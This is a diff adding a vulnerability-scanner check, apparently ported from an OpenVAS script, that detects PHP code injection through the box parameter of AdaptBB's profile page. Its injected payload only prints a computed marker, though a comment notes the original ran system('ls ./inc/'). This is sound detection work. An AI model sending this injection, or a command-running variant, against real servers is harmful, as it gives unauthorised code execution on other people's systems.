@@ -1,0 +1,81 @@
+# AdaptBB — PHP code injection through the box parameter of the profile page
+#
+# index.php?do=profile of AdaptBB 1.0 beta evaluates the box parameter as PHP, so a request carrying PHP tags
+# runs code on the server.
+#
+# Detection (QoD 97, benign): the box parameter carries PHP that prints "NOCTIS" followed by the product of two
+# random numbers, computed only by the server. The finding is reported when the reply holds that product right
+# after the marker. A page that merely reflects the parameter shows the source text, never the product, so no
+# further control is needed. Tried in the web root, /adaptbb and /AdaptBB.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/adaptbb_34452.nasl (GPL-2.0-only).
+# Differences from the NASL: the payload prints a computed marker instead of running a directory listing
+# (system("ls ./inc/")), and the marker is checked instead of a file name.
+uid: 3b8e51d2-6a47-4c9f-8d05-71e2c9a4f6b8
+name: "AdaptBB profile box parameter PHP code injection"
+description: |
+  The profile page of AdaptBB (1.0 beta) evaluates the box parameter as PHP code, so an unauthenticated
+  visitor can run code on the server.
+
+  This check requests index.php?do=profile in the web root, /adaptbb and /AdaptBB with a box parameter holding
+  PHP tags that print a marker followed by the product of two random numbers. The issue is reported when the
+  reply contains that product, which only the server executing the code can produce. The payload does not
+  run commands and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [adaptbb, php, code-injection, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2009/adaptbb_34452.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/34452"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/adaptbb", "/AdaptBB"]
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?do=profile&user=blabla&box=%3C?php%20echo%20%22%3Cpre%3E%22;%20echo%20%22NOCTIS%22.({{sc.a}}*{{sc.b}});%20echo%20%22%3C/pre%3E%22;?%3E"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: probe
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: probe.status == 200 && type_of(probe.body) == "string" && stridx(probe.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "AdaptBB profile box parameter PHP code injection"
+        description: "The AdaptBB profile page executed PHP code given in the box parameter: the reply contains the product of two random numbers that only the server evaluating the injected code can compute. Anyone who can reach the forum can run PHP code on the server."
+        remediation: "Upgrade AdaptBB to a release that fixes the box parameter handling, or remove it, and restrict access to the forum."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/index.php?do=profile with PHP code in the box parameter returned the computed marker {{sc.want}}"
+      stop: true
